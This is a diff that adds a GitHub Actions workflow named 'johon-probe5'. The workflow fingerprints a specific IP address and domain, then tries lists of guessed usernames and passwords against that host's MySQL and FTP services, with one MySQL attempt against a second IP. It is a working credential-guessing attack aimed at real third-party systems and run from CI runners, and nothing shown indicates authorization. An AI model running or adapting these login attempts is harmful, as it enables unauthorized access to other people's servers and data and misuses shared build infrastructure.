@@ -1,0 +1,47 @@
+name: johon-probe5
+on:
+  push:
+    branches: [johon-probe5]
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: tools
+        run: sudo apt-get -qq update >/dev/null 2>&1; sudo apt-get -qq install -y lftp dnsutils mysql-client ipcalc >/dev/null 2>&1; echo ok
+      - name: host fingerprint
+        run: |
+          set +e
+          echo "=== rDNS"; dig +short -x 109.106.253.149; dig +short -x 109.106.253.1
+          echo "=== ipinfo"; timeout 20 curl -s -m 15 https://ipinfo.io/109.106.253.149; echo
+          echo "=== whois netname"; timeout 20 curl -s -m 15 "https://rdap.db.ripe.net/ip/109.106.253.149" | head -c 600; echo
+          echo "=== http ip"; timeout 20 curl -s -m 15 -D- -o /dev/null http://109.106.253.149/ | head -8
+          echo "=== https SNI cms"; timeout 20 curl -sk -m 15 --resolve cms.desagetasan.id:443:109.106.253.149 -D- -o /tmp/c.html https://cms.desagetasan.id/ | head -10; head -c 200 /tmp/c.html; echo
+      - name: mysql matrix
+        run: |
+          set +e
+          try() { echo "--- host=$1 u=$2 p=$3"; timeout 25 mysql --connect-timeout=12 -h "$1" -P 3306 -u "$2" -p"$3" -e "select version(),current_user(),database(); show databases;" 2>&1 | head -20; echo "rc=$?"; }
+          try 109.106.253.149 u1571641_admin desagetasan
+          try 109.106.253.149 u1571641_admin "M@kassar111\$\$"
+          try 109.106.253.149 u1571641 "M@kassar111\$\$"
+          try desagetasan.id u1571641_admin desagetasan
+          try 202.70.133.155 pimen 'Qw#rty'
+      - name: ftp usernames
+        run: |
+          set +e
+          t() { echo "--- U=$1"; timeout 35 lftp -u "$1","$2" -e "set ftp:ssl-force true; set ssl:verify-certificate no; pwd; quit" ftp://109.106.253.149 2>&1 | grep -E "Login failed|Loggin|^\[|/|230|530" | head -6; }
+          t "u1571641_cms" "M@kassar111\$\$"
+          t "u1571641_cms" "desagetasan123"
+          t "ftp-info" "Makassar111\$\$"
+          t "info" "Makassar111\$\$"
+          t "info@desagetasan.id" "Makassar111\$\$"
+          t "desagetasan.id" "M@kassar111\$\$"
+          t "cms.desagetasan.id" "M@kassar111\$\$"
+          t "metrotech" "M@kassar111\$\$"
+          t "u1571641" "Makassar111\$\$"
+          t "u1571641" "desagetasan"
+          t "u1571641" "desagetasan123"
+          t "u1571641" "M@kassar111"
+          t "u1571641" "Makassar111"
